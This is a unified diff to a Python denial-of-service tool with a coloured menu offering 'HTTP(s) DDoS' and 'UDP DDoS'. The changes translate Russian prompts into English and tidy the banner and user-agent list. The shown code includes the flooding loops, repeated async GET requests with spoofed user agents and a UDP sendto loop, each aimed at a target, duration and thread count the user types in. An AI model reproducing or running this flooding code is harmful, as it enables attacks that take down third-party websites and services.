@@ -5,15 +5,12 @@ import random
 import time
 from pystyle import Colors, Colorate
 import subprocess
-import requests
 from bs4 import BeautifulSoup
 from pystyle import *
 import socket
 import os
-import csv
 from ipwhois import IPWhois
 from telebot import types
-import json
 from phonenumbers import geocoder, carrier, timezone
 from ctypes import wintypes
 
@@ -38,25 +35,23 @@ def show_banner():
 
       ╔══════════════════════════════════╗
       ║##################################║
-      ║#                                #║
-      ║#        [1] HTTP(s) DDoS        #║
-      ║#                                #║
-      ║#         [2] UDP DDoS           #║
-      ║#                                #║
-      ║#          [99] Выйти            #║
-      ║#                                #║
-      ║###############KIT################║
+      ║         [1] HTTP(s) DDoS         ║
+      ║                                  ║
+      ║          [2] UDP DDoS            ║
+      ║                                  ║
+      ║           [99] exit              ║
+      ║##################################║
       ╚══════════════════════════════════╝
     """
     print(Colorate.Vertical(Colors.blue_to_red, banner))
 
 USER_AGENTS = [
-  "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-  "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)",
-  "Mozilla/5.0 (X11; Linux x86_64)",
-  "Mozilla/5.0 (iPhone; CPU iPhone OS 14_2 like Mac OS X)",
-  "Mozilla/5.0 (Android 11; Mobile; rv:89.0)"
-                           'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)",
+            "Mozilla/5.0 (X11; Linux x86_64)",
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 14_2 like Mac OS X)",
+            "Mozilla/5.0 (Android 11; Mobile; rv:89.0)"
+            'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
             'Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
             'Mozilla/5.0 (Macintosh; Intel Mac OS X 10.{0}; rv:{1}.0) Gecko/20{2:02d}{3:02d} Firefox/{1}.0',
             'Mozilla/5.0 (X11; Linux x86_64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
@@ -1235,9 +1230,6 @@ USER_AGENTS = [
             'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_10_5) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/43.0.2357.124 Safari/537.36',
             'Mozilla/5.0 (Windows NT 6.3; Win64; x64; Trident/7.0; MAARJS; rv:11.0) like Gecko',
             'Mozilla/5.0 (Linux; Android 5.0; SAMSUNG SM-N900T Build/LRX21V) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/2.1 Chrome/34.0.1847.76 Mobile Safari/537.36'
-
-
-
             'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
             'Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:{0}.0) Gecko/{0}{1:02d} Firefox/{0}.0',
             'Mozilla/5.0 (Macintosh; Intel Mac OS X 10.{0}; rv:{1}.0) Gecko/20{2:02d}{3:02d} Firefox/{1}.0',
@@ -3807,13 +3799,14 @@ async def http_attack(target, duration, threads):
             "https://yandex.ru"
             "https://twitter.com"
             "https://facebook.com"
+            "https://duckduckgo.com"
         }
         while time.time() < end_time:
             try:
                 async with session.get(target, headers=headers) as response:
                     print(Colorate.Horizontal(Colors.blue_to_green, f"HTTP(s) {response.status} -> {target}"))
             except:
-                print(Colorate.Horizontal(Colors.red_to_yellow, f"Ошибка! {target}"))
+                print(Colorate.Horizontal(Colors.red_to_yellow, f"error! {target}"))
 
     end_time = time.time() + duration
     async with aiohttp.ClientSession() as session:
@@ -3828,9 +3821,9 @@ async def udp_attack(ip, port, duration, threads):
         while time.time() < end_time:
             try:
                 sock.sendto(data, (ip, port))
-                print(Colorate.Horizontal(Colors.blue_to_green, f"UDP Пакет -> {ip}:{port}"))
+                print(Colorate.Horizontal(Colors.blue_to_green, f"UDP packet -> {ip}:{port}"))
             except:
-                print(Colorate.Horizontal(Colors.red_to_yellow, f"Ошибка! -> {ip}:{port} "))
+                print(Colorate.Horizontal(Colors.red_to_yellow, f"error! -> {ip}:{port} "))
 
     end_time = time.time() + duration
     tasks = [send_packet() for _ in range(threads)]
@@ -3840,27 +3833,27 @@ def main_menu():
     while True:
         show_banner()
 
-        choice = input(Colorate.Horizontal(Colors.red_to_blue, "\nВыберите действие: "))
+        choice = input(Colorate.Horizontal(Colors.red_to_blue, "\nchoose: "))
 
         if choice == "1":
-            target = input(Colorate.Horizontal(Colors.green_to_blue,"\nВведите URL: "))
-            duration = int(input(Colorate.Horizontal(Colors.green_to_blue, "Введите длительность атаки (секунды): ")))
-            threads = int(input(Colorate.Horizontal(Colors.green_to_blue, "Введите кол-во потоков: ")))
+            target = input(Colorate.Horizontal(Colors.green_to_blue,"\nentry URL: "))
+            duration = int(input(Colorate.Horizontal(Colors.green_to_blue, "entry duration (seconds): ")))
+            threads = int(input(Colorate.Horizontal(Colors.green_to_blue, "entry number of threads: ")))
             asyncio.run(http_attack(target, duration, threads))
 
         elif choice == "2":
-            ip = input(Colorate.Horizontal(Colors.green_to_blue, "\nВведите IP-адрес: "))
-            port = int(input(Colorate.Horizontal(Colors.green_to_blue, "Введите порт (80, 443, 8080..): ")))
-            duration = int(input(Colorate.Horizontal(Colors.green_to_blue, "Введите длительность атаки (секунды): ")))
-            threads = int(input(Colorate.Horizontal(Colors.green_to_blue, "Введите кол-во потоков: ")))
+            ip = input(Colorate.Horizontal(Colors.green_to_blue, "\nentry ip address: "))
+            port = int(input(Colorate.Horizontal(Colors.green_to_blue, "entry port (80, 443, 8080..): ")))
+            duration = int(input(Colorate.Horizontal(Colors.green_to_blue, "entry attack duration (seconds): ")))
+            threads = int(input(Colorate.Horizontal(Colors.green_to_blue, "entry number of threads: ")))
             asyncio.run(udp_attack(ip, port, duration, threads))
 
         elif choice == "99":
-            print(Colorate.Horizontal(Colors.red_to_yellow, "\nВыход..."))
+            print(Colorate.Horizontal(Colors.red_to_yellow, "\nexit..."))
             subprocess.run(['python','main.py'])
 
         else:
-            print(Colorate.Horizontal(Colors.red, "\nНеверный выбор!"))
+            print(Colorate.Horizontal(Colors.red, "\nInvalid choice!"))
             time.sleep(2)
 
 if __name__ == "__main__":
